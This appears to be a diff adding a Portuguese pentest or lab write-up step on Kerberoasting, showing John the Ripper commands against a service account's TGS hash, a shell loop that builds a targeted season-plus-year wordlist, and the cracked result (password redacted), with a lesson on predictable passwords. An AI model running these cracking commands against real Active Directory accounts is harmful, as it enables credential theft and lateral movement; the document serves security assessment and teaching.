@@ -1,0 +1,25 @@
+AT-02 — Kerberoasting: quebra da password offline
+Kali, John the Ripper, hash TGS da svc-backup (ficheiro at02-kerberoast.hash)
+
+Tentativa 1 — dicionario rockyou (~14 milhoes de passwords reais vazadas):
+  $ john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt at02-kerberoast.hash
+  0g 0:00:00:07 DONE  ->  0 partidas (Session completed)
+  Em 7 segundos testou 14M de passwords reais e NAO partiu.
+
+Tentativa 2 — lista dirigida ao padrao corporativo (estacao/mes/empresa + ano), 288 candidatos:
+  $ for w in Outono outono Inverno inverno Primavera primavera Verao verao Verão Ribeira ribeira Janeiro; do
+      for y in $(seq 2019 2026); do printf '%s%s\n%s!%s\n%s%s!\n' "$w" "$y" "$w" "$y" "$w" "$y"; done
+    done > padroes-pt.txt            # 288 linhas
+  $ john --format=krb5tgs --wordlist=padroes-pt.txt at02-kerberoast.hash
+  1g 0:00:00:00 DONE  ->  1 partida (menos de 1 segundo)
+  svc-backup : ********              (padrao estacao+ano; valor real redigido, nao entra no repo)
+
+Licao:
+  O tamanho do dicionario nao chega. Uma password que segue um padrao previsivel
+  (estacao/mes/empresa + ano) cai a um ataque dirigido de poucas centenas de tentativas,
+  mesmo tendo resistido a 14 milhoes de passwords reais. O problema nao e o comprimento
+  (tem 10 caracteres) — e a previsibilidade.
+
+Resultado do passo:
+  Credenciais da svc-backup em poder do atacante.
+  svc-backup e membro de Suporte-TI -> ponte direta para o AT-03 (abuso de ACL sobre adm.ti).
